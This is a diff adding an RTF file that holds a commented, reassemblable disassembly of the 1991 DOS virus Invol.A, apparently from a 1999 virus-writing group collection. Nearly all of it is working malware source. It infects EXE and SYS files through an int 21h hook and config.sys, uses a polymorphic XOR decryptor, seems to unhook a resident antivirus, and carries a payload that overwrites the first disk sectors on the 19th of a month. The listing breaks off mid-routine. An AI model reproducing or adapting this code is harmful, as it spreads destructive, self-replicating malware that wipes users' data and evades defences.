@@ -1,0 +1,860 @@
+{\rtf1\ansi\deff0\deftab720{\fonttbl{\f0\fswiss MS Sans Serif;}{\f1\froman\fcharset2 Symbol;}{\f2\fmodern\fprq1\fcharset238 Courier New;}{\f3\fnil Courier Neu;}}
+{\colortbl\red0\green0\blue0;\red192\green192\blue192;}
+\deflang1031\pard\plain\f2\fs16\cf1 =-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[LineZer0 Network 99]=-=
+\par comment %
+\par 
+\par Name            : Invol.A
+\par Alias           : Involuntary.A
+\par Author          : ?
+\par Type            : TSR EXE/SYS infector
+\par Size            : in EXE files: 1368 bytes (plus polymorphic decryptor),
+\par                   in SYS files and memory: 2832 bytes
+\par Origin          : USA
+\par When            : 1991
+\par Status          : in the wild, rare
+\par Disassembled by : Black Jack /LineZer0 /Metaphase
+\par 
+\par Description:
+\par When an infected EXE file is run, the virus will open C:\\config.sys and
+\par search for a device= command. If it finds one, it will infect the SYS file
+\par given in the statement. The infection method is prepending the virus,
+\par similar to the third method described in my SYS infection tutorial (with
+\par the slight difference that a SYS file infected with Invol will have just one
+\par header, which is a little bit better than my method, when I think of it).
+\par If it finds no suitable file to infect, it tries create an infected dummy
+\par file called C:\\vansi.sys and register it by adding a device=vansi.sys
+\par statement at the beginning of config.sys, but it fails due to a bug.
+\par If an infected SYS file is loaded at bootup, the virus will stay resident
+\par as a part of the infected driver and hook int 21h, function 4B00h (execute
+\par file). All DOS EXE files executed afterwards will become infected with the
+\par standart EXE appending technique if they haven't been infected before. The
+\par virus is encrypted with a simple XOR in EXE files, but not in SYS files,
+\par and the decryption routine is slightly polymorph - some random nop
+\par instructions will be added before each infection.
+\par On the 19th of any month the virus will activate its payload: It will clear
+\par the screen, display a message, overwrite the first ten sectors of the
+\par primary harddisk and hang the computer.
+\par 
+\par Comments:
+\par This was one of the first virii which was able to infect SYS files.
+\par That's why I decided to disassemble it as a further example to my
+\par SYS infection tut.
+\par 
+\par Reassembly tested with Tasm 3.1 and TLink 3.0 .
+\par 
+\par         TASM /M invol
+\par         TLINK invol
+\par 
+\par %
+\par 
+\par 
+\par sys_header      EQU     14h
+\par marker          EQU     4C4Ah
+\par crypt_length    EQU     ((end_static-start) / 2)
+\par l_dummy_code    EQU     66
+\par 
+\par .model tiny
+\par .code
+\par org 0
+\par start:
+\par 
+\par ; PLEASE NOTE: the following code is the hook for the int21h of the virus.
+\par ; since this code is just executed if it is memory resident, and the TSR
+\par ; virus instance has a .SYS header, all offsets are shifted back for the
+\par ; length of the header (14h bytes).
+\par 
+\par ; ------------- INT 21h HOOK ----------------------------------------------
+\par new_int21h:
+\par                 cmp     ax,4B00h                ; exec function?
+\par                 je      exec
+\par                 jmp     org_int21h
+\par exec:
+\par                 push    ax                      ; save registers
+\par \tab \tab push\tab bx
+\par \tab \tab push\tab dx
+\par \tab \tab push\tab ds
+\par \tab \tab push\tab es
+\par 
+\par                 mov     ax,3D02h                ; open file read/write
+\par                 int     21h                     ; open the executed file
+\par 
+\par                 jnc     open_victim_ok          ; go on,if no error occured
+\par                 jmp     exit_infect             ; if error, then exit
+\par open_victim_ok:
+\par                 mov     bx,ax                   ; move handle to BX
+\par 
+\par                 mov     ax,cs                   ; DS=CS
+\par                 mov     ds,ax
+\par 
+\par                 mov     ah,3Fh                  ; read from file
+\par                 mov     cx,18h                  ; length of .EXE header
+\par                 mov     dx,offset exe_header+sys_header
+\par                 int     21h                     ; DS:DX=pointer to read buf
+\par                 jc      jmp_close_victim        ; if error, then close&quit
+\par 
+\par                 cmp     exe_id+sys_header,"ZM"  ; is it an .EXE file?
+\par                 jne     jmp_close_victim        ; if not, then close & exit
+\par 
+\par                 mov     ah,0                    ; get system timer to cx,dx
+\par                 int     1Ah                     ; Real time clock interrupt
+\par                 mov     crypt_key+sys_header, dx ; DX=new encrypt value
+\par 
+\par                 mov     ax,4202h                ; set file pointer to EOF
+\par                 mov     cx,0                    ; DX:CX=new offset
+\par                 mov     dx,0                    ; (relatice to EOF)
+\par \tab \tab int\tab 21h
+\par                 jc      jmp_close_victim        ; if error, then close&quit
+\par 
+\par                 mov     filelength_hi+sys_header,dx     ; save filesize
+\par                 mov     filelength_lo+sys_header,ax
+\par 
+\par                 sub     ax,2                    ; decrease file size by two
+\par \tab \tab sbb\tab dx,0
+\par                 mov     cx,dx                   ; set file pointer two
+\par                 mov     dx,ax                   ; bytes before EOF
+\par                 mov     ax,4200h                ; set file pointer relative
+\par                 int     21h                     ; to the beginning of file
+\par                 jc      jmp_close_victim        ; if error, quit infection
+\par 
+\par                 mov     cx,2                    ; read two bytes
+\par                 mov     dx,offset infection_mark+sys_header ; buffer offset
+\par                 mov     ah,3Fh                  ; DOS read file function
+\par \tab \tab int\tab 21h
+\par                 jc      jmp_close_victim        ; if error, quit infection
+\par 
+\par                 mov     ax,crc+sys_header       ; if infected, the CRC
+\par                                                 ; vylue in the exe header
+\par                                                 ; contains the crypt key
+\par                 xor     ax,infection_mark+sys_header ; decrypt marker
+\par                 cmp     ax,marker               ; already infected?
+\par                 jne     uninfected
+\par jmp_close_victim:
+\par                 jmp     close_victim            ; if already infected,close
+\par uninfected:
+\par                 mov     ah,2Ah                  ; DOS get date function
+\par \tab \tab int\tab 21h
+\par                 cmp     dl,19                   ; is today a 19th of month?
+\par                 je      payload                 ; if so, activate payload
+\par                 jmp     no_payload
+\par 
+\par payload:
+\par                 mov     ax,2                    ; set video mode to 80*25
+\par                 int     10h                     ; monochrome (and clrscr)
+\par 
+\par                                                 ; display message
+\par                 mov     dx,offset message+sys_header
+\par                 mov     ah,9                    ; DOS display message fnct.
+\par \tab \tab int\tab 21h
+\par                 
+\par                                                 ; trash disk(w0w,h0w 31337)
+\par                 mov     al,2                    ; drive 2 (first hdd)
+\par                 mov     cx,10                   ; number sectors to write
+\par                 mov     dx,1                    ; DX=start to write
+\par                 int     26h                     ; DOS absolute disk write
+\par 
+\par hang_system:    jmp     short hang_system       ; endless loop
+\par 
+\par message db      'You have helped spread this virus.', 0Dh, 0Ah
+\par         db      'This has been a message from your friendly', 0Dh, 0Ah
+\par         db      'neighborhood infection service.', 0Dh, 0Ah
+\par         db      'Thank you for your involuntary cooperation.', 0Dh, 0Ah,"$"
+\par 
+\par no_payload:                                     ; continue infection
+\par 
+\par                 mov     ax,filelength_lo+sys_header ; loword filesize to AX
+\par                 and     ax,0Fh                  ;already padded to paragr?
+\par                 jnz     pad_filesize            ; if not, then pad it!
+\par                 mov     dx,filelength_hi+sys_header ; hiword filesize to DX
+\par                 mov     ax,filelength_lo+sys_header ; loword filesize to AX
+\par                 jmp     short padding_ok
+\par                 nop                             ; fucking MASM!
+\par pad_filesize:
+\par                 mov     dl,10h                  ; DL=10h
+\par                 sub     dl,al                   ;difference to next paragr.
+\par                 mov     dh,0                    ; DX=DL
+\par                 add     filelength_lo+sys_header,dx     ; padd filesize
+\par                 adc     filelength_hi+sys_header,0
+\par                 mov     cx,0                    ; CX=0
+\par                 mov     ax,4202h                ; set filepointer to padded
+\par                 int     21h                     ; value
+\par                 jnc     padding_ok              ; if no error, go on
+\par                 jmp     close_victim            ; else close & quit
+\par padding_ok:
+\par 
+\par                 ; AX=low word filesize, DX=high word filesize
+\par 
+\par                 mov     cx,4                    ; rotate four times
+\par rotate_loop:
+\par                 shr     dx,1                    ; rightmost bit into carry
+\par                 rcr     ax,1                    ; Rotate right thru carry
+\par                 loop    rotate_loop
+\par 
+\par                 ; AX holds now the filesize in paragraphs (if the file
+\par                 ; wasn't bigger than 1MB)
+\par 
+\par                 sub     ax,header_size+sys_header ; AX=size of progr. image
+\par                 add     mini_para+sys_header,ax ; mimimal additional memory
+\par 
+\par                 mov     dx,cs_start+sys_header  ; save original start CS
+\par                 mov     orig_cs+sys_header,dx
+\par                 mov     dx,ip_start+sys_header  ; save original start IP
+\par                 mov     orig_ip+sys_header,dx
+\par                 mov     dx,ss_start+sys_header  ; save original start SS
+\par                 mov     orig_ss+sys_header,dx
+\par                 mov     dx,sp_start+sys_header  ; save original start SP
+\par                 mov     orig_sp+sys_header,dx
+\par 
+\par                 mov     cs_start+sys_header,ax  ; set new start CS to virus
+\par                 mov     ip_start+sys_header,offset decryptor_start
+\par                                                 ; set new start IP to virus
+\par                 add     ax, ((stack_space-start) / 16)  ; calc new start SS
+\par                 mov     ss_start+sys_header,ax  ; and set it
+\par                 mov     sp_start+sys_header,(top_of_stack-stack_space)
+\par                                                 ; set new start SP value
+\par                 mov     ax,crypt_key+sys_header ; set CRC value in the exe
+\par                 mov     crc+sys_header,ax       ; header to crypt key (for
+\par                                                 ; already infected test)
+\par                 mov     si,offset start+sys_header  ; SI=start virus body
+\par                 mov     di,ds                   ; ES=DS
+\par \tab \tab mov\tab es,di
+\par                 mov     di,offset encryption_buffer+sys_header
+\par                                                 ; DI=offset encryption buf
+\par                 mov     cx,crypt_length         ; length to crypt (words)
+\par                 mov     dx,crypt_key+sys_header ; DX=crypt key
+\par                 cld                             ; clear direction flag
+\par 
+\par encrypt_loop:
+\par                 lodsw                           ; load a word from virus
+\par                 xor     ax,dx                   ; crypt it
+\par                 stosw                           ; store the encrypted word
+\par                 loop    encrypt_loop
+\par 
+\par ; ------------- "POLY" ENGINE ---------------------------------------------
+\par 
+\par                 mov     si,offset decryptor+sys_header
+\par                                                 ; SI=offset decryptor code
+\par                 shr     dx,1                    ; set carry flag randomly
+\par                 jnc     no_nop_at_start
+\par                 mov     byte ptr [di],90h       ; add NOP at the beginning
+\par                 inc     di                      ; one byte added
+\par no_nop_at_start:
+\par                 movsw                           ; these 6 moved bytes are:
+\par                 movsw                           ; mov dx, crypt_key
+\par                 movsw                           ; mov cx, crypt_length
+\par 
+\par                 ; the rest of the decryptor consists of ten blocks of
+\par                 ; instructions with two bytes each.
+\par 
+\par                 mov     cx,10
+\par 
+\par build_decryptor:
+\par                 cmp     cx,3                    ; CX=3? (head crypt loop)
+\par                 jne     not_loop_head
+\par                 mov     bp,di                   ; save the loop-head to BP
+\par not_loop_head:
+\par                 shr     dx,1                    ; set carry flag randomly
+\par                 jnc     dont_insert_nop
+\par                 mov     byte ptr [di],90h       ; insert a NOP instruction
+\par                 inc     di                      ; one byte added
+\par dont_insert_nop:
+\par                 movsw                           ; move 1 instruction block
+\par                 loop    build_decryptor
+\par 
+\par                 mov     al,0E2h                 ; 0E2h=opcode loop
+\par                 stosb                           ; store the loop opcode
+\par                 sub     bp,di                   ; calculate distance to
+\par                 dec     bp                      ; head of decrypt loop
+\par                 mov     ax,bp                   ; AX=distance for the loop
+\par                 stosb                           ; store the distance
+\par                 mov     al,0E9h                 ; 0E9h=opcode jmp near
+\par                 stosb                           ; store the near jump
+\par                 mov     ax,offset virus_start-2 ; calculate jump distance
+\par                 sub     ax,di                   ; to the label virus_start
+\par                 add     ax,offset encryption_buffer+sys_header
+\par                 stosw                           ; store the jump distance
+\par                 mov     ax,marker               ; AX=marker
+\par                 xor     ax,crypt_key+sys_header ; crypt marker
+\par                 mov     [di],ax                 ; add encrypted marker word
+\par                 add     di,2                    ; at the end of virus
+\par                 sub     di,offset encryption_buffer+sys_header
+\par                 ; calc length of encrypted virus + polymorphic decryptor
+\par 
+\par ; ------------- END POLY ENGINE -------------------------------------------
+\par 
+\par                                                 ; write whole virus
+\par                 mov     cx,di                   ; CX=length to write
+\par                 mov     dx,offset encryption_buffer+sys_header ; start offs
+\par                 mov     ah,40h                  ; DOS write function
+\par \tab \tab int\tab 21h
+\par                 jc      close_victim            ; if error, then quit
+\par 
+\par                                                 ; update filesize in header
+\par                 add     filelength_lo+sys_header,ax  ; update filesize
+\par                 adc     filelength_hi+sys_header,0
+\par                 mov     dx,filelength_hi+sys_header  ; filesize to DX:AX
+\par                 mov     ax,filelength_lo+sys_header
+\par \tab \tab mov\tab dh,dl
+\par                 mov     dl,ah                   ; DX=filesize div 256
+\par                 shr     dx,1                    ; DX=filesize div 512
+\par                                                 ; CF=lowest bit of old DX
+\par                 mov     ah,0                    ; AH=0
+\par                 rcl     ah,1                    ; insert carry flag
+\par                                                 ; AX=filesize mod 512
+\par                 inc     dx                      ; round up DX
+\par                 mov     div512+sys_header,dx    ; update filesize in header
+\par                 mov     mod512+sys_header,ax
+\par 
+\par                 mov     dx,filelength_hi+sys_header     ; DX:AX=filesize
+\par                 mov     ax,filelength_lo+sys_header
+\par 
+\par                 mov     cx,4                    ; shift four times
+\par 
+\par rotate_loop2:
+\par                 shr     dx,1                    ; rightmost bit into carry
+\par                 rcr     ax,1                    ; Rotate right thru carry
+\par                 loop    rotate_loop2
+\par 
+\par                 ; AX holds now the filesize in paragraphs (if the file
+\par                 ; wasn't bigger than 1MB)
+\par 
+\par                 sub     ax,header_size+sys_header ; AX=image size in paragr
+\par                 sub     mini_para+sys_header,ax ; subtract new image size
+\par                 jnb     not_negative            ; negative number?
+\par                 mov     mini_para+sys_header,0  ; if so, then set it to 0
+\par not_negative:
+\par 
+\par                 mov     cx,0                    ; move file pointer to the
+\par                 mov     dx,0                    ; beginning of the file
+\par                 mov     ax,4200h                ; DOS move file pointer fct
+\par \tab \tab int\tab 21h
+\par                 jc      close_victim            ; if error, then quit
+\par 
+\par                                                 ; write modified header
+\par                 mov     cx,18h                  ; length exe header
+\par                 mov     dx,offset exe_header+sys_header ; offset write buf.
+\par                 mov     ah,40h                  ; DOS write function
+\par \tab \tab int\tab 21h
+\par 
+\par close_victim:
+\par                 mov     ah,3Eh                  ; close the victim file
+\par \tab \tab int\tab 21h
+\par 
+\par exit_infect:
+\par                 pop     es                      ; restore registers
+\par \tab \tab pop\tab ds
+\par \tab \tab pop\tab dx
+\par \tab \tab pop\tab bx
+\par \tab \tab pop\tab ax
+\par 
+\par org_int21h:
+\par                 db      0EAh                    ; jmp far
+\par org_int21h_offs dw      40EBh
+\par org_int21h_segm dw      19h
+\par 
+\par ; ------------- END OF INT21h HOOK ----------------------------------------
+\par 
+\par ; ------------- DECRYPTOR CODE --------------------------------------------
+\par decryptor:
+\par                 db 0BAh                         ; mov dx, crypt_key
+\par crypt_key       dw 8892h
+\par 
+\par                 mov     cx,crypt_length         ; length to decrypt (words)
+\par                 mov     bp,ds                   ; BP=DS (PSP address)
+\par                 mov     ax,cs                   ; set ES=DS=AX=CS=virus-seg
+\par \tab \tab mov\tab ds,ax
+\par \tab \tab mov\tab es,ax
+\par                 xor     si,si
+\par                 mov     di,si                   ; DI=SI=0
+\par                 cld                             ; clear direction flag
+\par decrypt_loop:
+\par                 nop                             ; to make two bytes blocks
+\par                 lodsw                           ; load load encrypted word
+\par                 nop                             ; to make two bytes blocks
+\par                 xor     ax,dx                   ; decrypt one word
+\par                 stosw                           ; store decrypted word
+\par                 nop                             ; to make two bytes blocks
+\par 
+\par 
+\par ; ------------- START OF VIRUS EXECUTION IN EXE FILES (AFTER DECRYPTOR) ---
+\par virus_start:
+\par                 mov     ds,bp                   ; BP=original DS value
+\par                 mov     si,80h                  ; DS:SI=command line addr
+\par                 mov     di,offset commandline   ; ES:DI=buf to save cmdln
+\par                 mov     cx,40h                  ; length cmdln=40h words
+\par                 rep     movsw                   ; move the commandline
+\par 
+\par                 mov     ax,es                   ; set DS back to virus segm
+\par \tab \tab mov\tab ds,ax
+\par                 mov     ax,bp                   ; AX=PSP address
+\par                 add     ax,10h                  ; AX=start segm prog-image
+\par                 add     orig_cs,ax              ; fix up the original
+\par                 add     orig_ss,ax              ; segments
+\par 
+\par ; I'm not 100% sure what the following code is for, but it seems that it is
+\par ; a retro function that unloads some TSR AV watchdog.
+\par 
+\par                 mov     ax,0
+\par                 mov     ds,ax                   ; DS=IVT segment
+\par                 les     bx,dword ptr ds:[21h*4] ; ES:BX=orig int21h address
+\par                 cmp     bx,0CB6h
+\par                 jne     AV_not_loaded
+\par                 cmp     byte ptr es:[bx],9Ch    ; 9Ch=opcode pushf
+\par                 jne     AV_not_loaded
+\par                 les     ax,dword ptr es:[02C5h] ; Load seg:offset ptr
+\par \tab \tab cli\tab \tab \tab \tab ; Disable interrupts
+\par                 mov     ds:[21h*4],ax           ; restore original(?)int21h
+\par                 mov     word ptr ds:[21h*4+2],es; vector(to unhook TSR AV?)
+\par \tab \tab sti\tab \tab \tab \tab ; Enable interrupts
+\par AV_not_loaded:
+\par 
+\par                 mov     ax,cs                   ; ES=DS=CS=virus segment
+\par \tab \tab mov\tab ds,ax
+\par \tab \tab mov\tab es,ax
+\par 
+\par                 mov     ax,3D00h                ; open file for read
+\par                 mov     dx,offset config_sys    ; open "c:\\config.sys"
+\par \tab \tab int\tab 21h
+\par                 jc      JMP_restore_host        ; exit if error happened
+\par                 mov     bx,ax                   ; BX=handle
+\par 
+\par                                                 ; read config.sys file
+\par                 mov     dx,offset buffer        ; DS:DX=address buffer
+\par                 mov     cx,400h                 ; read 400h bytes
+\par                 mov     ah,3Fh                  ; read from file function
+\par \tab \tab int\tab 21h
+\par                 jc      JMP_close_file          ; if error, then close&quit
+\par 
+\par                 mov     cx,ax                   ; AX=number of read bytes
+\par                 mov     size_config_sys,ax      ; save it
+\par                 mov     si,offset buffer        ; SI=start config.sys buf
+\par 
+\par search_device:
+\par                 lodsb                           ; load a byte of config.sys
+\par                 cmp     al,'D'                  ; is it a 'D'(from DEVICE)?
+\par                 je      found_d
+\par                 cmp     al,'d'                  ; is it a 'd'(from device)?
+\par                 loopne  search_device           ; not equal? and CX != 0 ?
+\par 
+\par                 jcxz    device_not_found        ; searched all config.sys?
+\par found_d:
+\par                 mov     di,offset evice         ; "EVICE" (rest of device)
+\par 
+\par compare_evice:
+\par                 lodsb                           ; load a byte of config.sys
+\par                 cmp     al,'a'                  ; is it uppercase?
+\par                 jb      uppercase
+\par                 sub     al,20h                  ; convert to uppercase
+\par uppercase:
+\par                 scasb                           ; is equal to EVICE byte ?
+\par                 loope   compare_evice           ; jump while equal & CX!=0
+\par 
+\par                 jcxz    device_not_found        ; searched all config.sys ?
+\par                 cmp     di,offset end_evice     ; end of string to compare?
+\par                 loopne  search_device
+\par 
+\par                 ; We have found a device entry in the config.sys now
+\par 
+\par                 mov     di,si                   ; DI=SI=offset of the end
+\par                                                 ; of the device instruction
+\par \tab \tab dec\tab di
+\par                 mov     al,'='
+\par                 repne   scasb                   ; search for the equal sign
+\par 
+\par                 ;DI now points after the equal sign of the device statement
+\par                 ;now search for the start of the name of the victim file
+\par 
+\par                 mov     al,'A'                  ; search until some letter
+\par start_of_sys_name:
+\par                 scasb                           ; Scan until the filename
+\par                 ja      start_of_sys_name
+\par                 mov     si,di                   ; save start of filename
+\par 
+\par                 ; now  search for the end of the name of the victim file
+\par 
+\par                 mov     al,' '                  ; search until no more char
+\par end_of_sys_name:
+\par                 scasb                           ; Scan until end filename
+\par                 jb      end_of_sys_name
+\par 
+\par                 mov     byte ptr [di-1],0       ; set 0 after filename
+\par 
+\par                 mov     di,si                   ; set DI=start of filename
+\par \tab \tab sub\tab di,4
+\par                 cmp     byte ptr [si],':'       ; is there a drive letter?
+\par                 je      doublepoint_found
+\par \tab \tab dec\tab si
+\par                 jmp     short no_doublepoint
+\par                 nop                             ; MASM used?
+\par doublepoint_found:
+\par \tab \tab add\tab di,2
+\par \tab \tab inc\tab si
+\par no_doublepoint:
+\par                 cmp     byte ptr [si],'\\'       ; does path start with "\\"?
+\par                 jne     no_backslash
+\par \tab \tab inc\tab di
+\par no_backslash:
+\par                 mov     dx,di                   ; DX=start final filename
+\par                 mov     si,offset vansi_sys     ; "C:\\vansi.sys"
+\par                 mov     cx,3                    ; move three bytes
+\par                 rep     movsb                   ; move C:\\ before filename
+\par 
+\par                 mov     ax,3D02h                ; open found SYS file
+\par \tab \tab int\tab 21h
+\par                 jc      device_not_found        ; error in opening :-(
+\par                 jmp     infect_sys_file         ; infect opened SYS file!
+\par 
+\par JMP_restore_host: jmp   restore_host            ; quit virus execution
+\par JMP_close_file: jmp   close_file                ; close file & quit
+\par 
+\par device_not_found:
+\par 
+\par ; no device= string in config sys found, so the virus adds its own entry
+\par ; in the beginning and creates a infected dummy file.
+\par 
+\par                 mov     ah,3Eh                  ; close config.sys file
+\par \tab \tab int\tab 21h
+\par                 jc      JMP_restore_host        ; quit if error
+\par 
+\par                 mov     ax,3D02h                ; reopen config.sys r/w
+\par                                                 ; BUG!! DS:DX=doesn't point
+\par                                                 ; to "config.sys" anymore!
+\par \tab \tab int\tab 21h
+\par                 jc      JMP_restore_host        ; quit if error
+\par                 mov     bx,ax                   ; move handle to bx
+\par 
+\par                 mov     ah,3Fh                  ; read from file
+\par                 mov     cx,0FFFFh               ; read it ALL
+\par                 mov     dx,offset buffer + l_device_vansi
+\par                                                 ; DS:DX=address read buffer
+\par                                                 ; (shiftet back this time)
+\par \tab \tab int\tab 21h
+\par                 jc      JMP_close_file          ; quit if error
+\par 
+\par                 mov     di,offset buffer        ; ES:DI=destination
+\par                 mov     si,offset device_vansi  ; DS:SI=source
+\par                                                 ; ("device=vansi.sys")
+\par                 mov     cx,l_device_vansi       ; length to move
+\par                 rep     movsb                   ; copy our string at
+\par                                                 ; beginning of config.sys
+\par                                                 ; buffer
+\par 
+\par                 mov     ax,4200h                ; set file pointer to BOF
+\par                 mov     cx,0                    ; CX=DX=beginning of file
+\par \tab \tab mov\tab dx,0
+\par \tab \tab int\tab 21h
+\par                 jc      JMP_close_file          ; quit if error
+\par 
+\par                                                 ; write modified config.sys
+\par                 mov     cx,size_config_sys      ; CX=size config.sys file
+\par                 add     cx,l_device_vansi       ; length of the string
+\par                                                 ; added to config.sys file
+\par                 nop                             ; why's that stupid nop?!
+\par                 mov     dx,offset buffer        ; DS:DX=address of buffer
+\par                 mov     ah,40h                  ; write to file function
+\par \tab \tab int\tab 21h
+\par                 jc      JMP_close_file          ; quit if error
+\par 
+\par                 mov     ah,3Eh                  ; close config.sys again
+\par \tab \tab int\tab 21h
+\par                 jc      JMP_restore_host        ; quit if error
+\par 
+\par                 ; generate header for the dummy file C:\\vansi.sys
+\par                 mov     ax,8013h                ; .sys file attribs
+\par                 mov     new_sys_attribs,ax      ;  for dummy
+\par                 mov     ax, (dummy_strategy - dummy_file_code + sys_header)
+\par                                                 ; orig ofs strategy routine
+\par                 mov     org_strat_offs,ax       ; of the dummy .sys file
+\par                 mov     ax,(dummy_interrupt - dummy_file_code + sys_header)
+\par                                                 ; orig ofs interruptroutine
+\par                 mov     org_intr_offs,ax        ; of the dummy .sys file
+\par                 mov     cx,4                    ; move four words
+\par                 mov     si,offset vansi_name    ; name of dummy .sys file
+\par                 mov     di,offset new_sys_name  ; name in new SYS header
+\par                 rep     movsw                   ; move the driver name
+\par 
+\par                 ; copy code of dummy file to correct location
+\par                 mov     si,offset dummy_file_code ;source of dummyfile code
+\par                 mov     di,offset host_code     ; destination
+\par                 mov     cx,(l_dummy_code / 2)   ; length to move
+\par                 rep     movsw                   ; move the code
+\par 
+\par                 mov     ah,3Ch                  ; create file function
+\par                 mov     cx,2                    ; hidden file
+\par                 mov     dx,offset vansi_sys     ; "C:\\vansi.sys"
+\par                 int     21h                     ; create a dummy .sys file
+\par                 jnc     create_file_ok          ; no error occured
+\par                 jmp     restore_host
+\par create_file_ok:
+\par                 mov     bx,ax                   ; handle to BX
+\par                 mov     host_length,l_dummy_code ; length of dummy victim
+\par                 jmp     short write_infected_sys_file
+\par                 nop                             ; single-step assembler...
+\par 
+\par infect_sys_file:
+\par                 mov     cx,ax                   ; CX=handle of .sys victim
+\par                 mov     ah,3Eh                  ; close config.sys
+\par \tab \tab int\tab 21h
+\par                 mov     bx,cx                   ; BX=handle of .sys victim
+\par                 jc      close_file              ; quit if error in closing
+\par 
+\par                                                 ; read in complete sys file
+\par                 mov     dx,offset buffer        ; DS:DX=buffer offset
+\par                 mov     cx,0FFFFh               ; the WHOLE .SYS file
+\par                 mov     ah,3Fh                  ; DOS read file function
+\par \tab \tab int\tab 21h
+\par                 jc      close_file              ; quit if error in reading
+\par 
+\par                 mov     host_length,ax          ; save length of host file
+\par                 mov     ax,host_inf_marker      ; inf. marker in SYS header
+\par                 cmp     ax,marker               ; already infected?
+\par                 je      close_file              ; close if already infected
+\par 
+\par                 ; save important header values of victim
+\par                 mov     ax,host_strat_offs      ; save strategy routine
+\par                 mov     org_strat_offs,ax
+\par                 mov     ax,host_intr_offs       ; save interrupt routine
+\par                 mov     org_intr_offs,ax
+\par                 mov     ax,host_sys_attribs     ; copy SYS attribs of host
+\par                 mov     new_sys_attribs,ax      ; to the new SYS header
+\par                 mov     cx,4                    ; copy SYS name of host to
+\par                 mov     si,offset host_sys_name ; the new SYS header
+\par                 mov     di,offset new_sys_name
+\par                 rep     movsw
+\par 
+\par                 mov     cx,0                    ; move file pointer to
+\par                 mov     dx,0                    ; beginning of file
+\par                 mov     ax,4200h                ; move file pointer fnct
+\par                 int     21h                     ; relative to file start
+\par                 jc      close_file              ; quit if error
+\par 
+\par write_infected_sys_file:
+\par                 mov     new_sys_infected,marker ; mark file as infected
+\par 
+\par                                                 ; write new header
+\par                 mov     cx,sys_header           ; length of victim header
+\par                                                 ; including infection mark
+\par                 mov     dx,offset new_sys_header  ; offset of write buffer
+\par                 mov     ah,40h                  ; DOS write file function
+\par \tab \tab int\tab 21h
+\par                 jc      close_file              ; abort if error
+\par 
+\par                                                 ; write virus body to file
+\par                 mov     dx,offset start         ; offset of write buffer
+\par                 mov     cx,0AFCh                ; length of virus in sys
+\par                 mov     ah,40h                  ; DOS write function
+\par \tab \tab int\tab 21h
+\par                 jc      close_file              ; Jump if carry Set
+\par 
+\par                                                 ; write host code
+\par                 mov     cx,host_length          ; length of host code
+\par                 mov     dx,offset buffer        ; offset of write buffer
+\par                 mov     ah,40h                  ; DOS write function
+\par \tab \tab int\tab 21h
+\par close_file:
+\par                 mov     ah,3Eh                  ; close config.sys file
+\par \tab \tab int\tab 21h
+\par 
+\par restore_host:
+\par                 mov     es,bp                   ; set ES=PSP segment
+\par                 mov     di,80h                  ; command line offset
+\par                 mov     si,offset commandline   ; offset of saved cmndline
+\par                 mov     cx,40h                  ; length of cmdline buffer
+\par                 rep     movsw                   ; mov saved cmdline back
+\par                 mov     ds,bp                   ; set DS=PSP segment
+\par 
+\par \tab \tab cli\tab \tab \tab \tab ; Disable interrupts
+\par                 db      0B8h                    ; mov ax, orig_ss
+\par orig_ss         dw      0   
+\par                 mov     ss,ax                   ; restore host stack segm
+\par                 db      0BCh                    ; mov sp, orig_sp
+\par orig_sp         dw      offset top_of_stack     ; restore host stack pntr
+\par \tab \tab sti\tab \tab \tab \tab ; Enable interrupts
+\par 
+\par                 db      0EAh                    ; jump far to host entry
+\par orig_ip         dw      0                       ; 1st gen: jmp to int 20h
+\par orig_cs         dw      -10h                    ; in PSP
+\par ; ------------- END EXE CODE ----------------------------------------------
+\par 
+\par ; ------------- VIRUS DATA ------------------------------------------------
+\par config_sys      db      "c:\\config.sys", 0
+\par evice           db      "EVICE", 0
+\par end_evice:
+\par vansi_sys       db      "C:\\vansi.sys", 0
+\par device_vansi    db      "device=vansi.sys", 0Dh, 0Ah
+\par l_device_vansi  =       $ - offset device_vansi
+\par                 nop                             ; a stupid nop
+\par vansi_name      db      "vansi   "              ; driver name for dummy
+\par 
+\par ; ------------- CODE FOR DUMMY FILE ---------------------------------------
+\par dummy_file_code:
+\par dummy_strategy:
+\par                 mov     cs:[db_offs - dummy_file_code + sys_header],bx
+\par                 mov     cs:[db_segm - dummy_file_code + sys_header],es
+\par \tab \tab retf\tab \tab \tab \tab ; Return far
+\par 
+\par db_offs         dw 0
+\par db_segm         dw 0
+\par 
+\par dummy_interrupt:
+\par \tab \tab push\tab bx
+\par \tab \tab push\tab es
+\par                 mov     bx,cs:[db_offs - dummy_file_code + sys_header]
+\par                 mov     es,cs:[db_segm - dummy_file_code + sys_header]
+\par \tab \tab mov\tab word ptr es:[bx+3],0
+\par \tab \tab mov\tab word ptr es:[bx+0Eh],42h
+\par \tab \tab mov\tab es:[bx+10h],cs
+\par \tab \tab pop\tab es
+\par \tab \tab pop\tab bx
+\par \tab \tab retf\tab \tab \tab \tab ; Return far
+\par 
+\par ; ------------- END DUMMY FILE CODE ---------------------------------------
+\par 
+\par                                                 ; strategy routine
+\par jmp_org_strat:  db      0EAh                    ; jmp far
+\par org_strat_offs  dw      ?
+\par org_strat_segm  dw      ?
+\par 
+\par                                                 ; interrupt routine
+\par jmp_org_intr:   db      0EAh                    ; jmp far
+\par org_intr_offs   dw      ?
+\par org_intr_segm   dw      ?
+\par 
+\par 
+\par ; The following are the strategy and interrupt routines of the virus. They
+\par ; are only called once, when the installation routine of the .sys file is
+\par ; called. Then they set the offsets of the routines in the .sys header to
+\par ; jmp_org_strat and jmp_org_intr , which are far jumps to the routines of
+\par ; the host file. The interrupt routine besides hooks int 21h.
+\par ;
+\par ; PLEASE NOTE: since this code is just executed if it is memory resident,
+\par ; and the resident virus instance has a .SYS header, all offsets are
+\par ; shifted back for the length of the sys header (14h bytes).
+\par 
+\par virus_strategy_routine:
+\par                 push    ax                      ; save AX
+\par                 mov     ax,cs                   ; AX=CS
+\par                 add     ax,0B1h                 ; AX=beginning of host code
+\par                                                 ; 0B1h=virus size in SYS
+\par                                                 ; files in paragraphs
+\par                 mov     cs:[org_strat_segm+sys_header],ax  ; fix up far jmp
+\par                 mov     cs:[org_intr_segm+sys_header],ax   ; fix up far jmp
+\par                 mov     ax,offset jmp_org_strat+sys_header ;new strat rout
+\par                 mov     cs:[6],ax               ; set new strat routine ofs
+\par                 pop     ax                      ; restore AX
+\par                 jmp     short jmp_org_strat     ; jmp to host's strat rout
+\par 
+\par 
+\par virus_interrupt_routine:
+\par                 push    ax                      ; save registers
+\par \tab \tab push\tab bx
+\par \tab \tab push\tab ds
